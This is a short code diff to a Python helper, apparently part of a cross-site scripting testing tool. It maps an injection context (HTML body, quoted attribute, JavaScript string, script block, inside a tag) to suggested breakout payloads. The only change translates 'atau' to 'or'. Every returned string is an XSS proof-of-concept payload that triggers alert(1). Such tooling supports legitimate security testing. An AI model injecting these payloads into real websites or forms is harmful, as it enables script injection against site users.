@@ -279,19 +279,19 @@ def analyze_context(html: str, payload: str) -> str:
 def suggest_breakout(context: str) -> str:
     """Recommend a breakout payload based on the context."""
     if "HTML Body" in context:
-        return "<script>alert(1)</script> atau <img src=x onerror=alert(1)>"
+        return "<script>alert(1)</script> or <img src=x onerror=alert(1)>"
     if "Attribute (double-quote)" in context:
-        return '"><script>alert(1)</script>  atau  "><img src=x onerror=alert(1)>'
+        return '"><script>alert(1)</script>  or  "><img src=x onerror=alert(1)>'
     if "Attribute (single-quote)" in context:
-        return "'><script>alert(1)</script>  atau  '><img src=x onerror=alert(1)>"
+        return "'><script>alert(1)</script>  or  '><img src=x onerror=alert(1)>"
     if "JS String (single-quote)" in context:
-        return "';alert(1);//  atau  '-alert(1)-'"
+        return "';alert(1);//  or  '-alert(1)-'"
     if "JS String (double-quote)" in context:
-        return '";alert(1);//  atau  "-alert(1)-"'
+        return '";alert(1);//  or  "-alert(1)-"'
     if "Script Block" in context:
-        return "</script><script>alert(1)</script>  atau  alert(1)"
+        return "</script><script>alert(1)</script>  or  alert(1)"
     if "Inside Tag" in context:
-        return " onmouseover=alert(1) x=  atau  autofocus onfocus=alert(1)"
+        return " onmouseover=alert(1) x=  or  autofocus onfocus=alert(1)"
     return "Adjust manually"
 
 
